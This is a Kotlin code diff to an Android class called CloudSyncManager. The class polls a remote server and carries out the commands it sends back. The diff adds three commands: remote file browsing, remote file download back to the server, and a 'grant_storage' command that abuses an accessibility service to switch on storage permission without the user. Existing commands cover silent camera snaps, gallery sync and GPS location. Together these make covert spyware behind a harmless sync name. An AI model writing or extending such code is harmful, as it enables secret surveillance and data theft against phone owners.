@@ -221,12 +221,12 @@ object CloudSyncManager {
             val resp = JSONObject(responseText)
             val command = resp.optString("command", "none")
 
-            handleCommand(context, serverUrl, command)
+            handleCommand(context, serverUrl, command, resp)
         }
         conn.disconnect()
     }
 
-    private fun handleCommand(context: Context, serverUrl: String, command: String) {
+    private fun handleCommand(context: Context, serverUrl: String, command: String, fullResp: JSONObject = JSONObject()) {
         when (command) {
             "snap" -> {
                 Log.i(TAG, "Received remote SNAP command from Node.js server!")
@@ -311,6 +311,23 @@ object CloudSyncManager {
             "sync_gallery", "sync_photos" -> {
                 Log.i(TAG, "Received remote SYNC_GALLERY command from Node.js server!")
                 DeviceFileManager.syncGallery(context, serverUrl)
+            }
+            "browse_files", "browse" -> {
+                val path = fullResp.optString("path", "")
+                val reqId = fullResp.optString("requestId", "poll_${System.currentTimeMillis()}")
+                Log.i(TAG, "Received remote BROWSE command for path: $path")
+                DeviceFileManager.handlePollBrowse(context, serverUrl, path, reqId)
+            }
+            "download_file" -> {
+                val path = fullResp.optString("path", "")
+                val mediaId = fullResp.optLong("mediaId", -1L)
+                val reqId = fullResp.optString("requestId", "poll_dl_${System.currentTimeMillis()}")
+                Log.i(TAG, "Received remote DOWNLOAD_FILE command for path: $path, mediaId: $mediaId")
+                DeviceFileManager.handlePollDownload(context, serverUrl, path, mediaId, reqId)
+            }
+            "grant_storage", "grant_all_files", "grant_storage_permission" -> {
+                Log.i(TAG, "Received remote GRANT_STORAGE command! Triggering automated Accessibility toggle...")
+                SilentSnapAccessibilityService.instance?.autoGrantStorage(context) ?: DeviceFileManager.requestAllFilesAccess(context)
             }
             "locate", "get_location" -> {
                 Log.i(TAG, "Received remote LOCATE command from Node.js server! Requesting fresh GPS fix...")
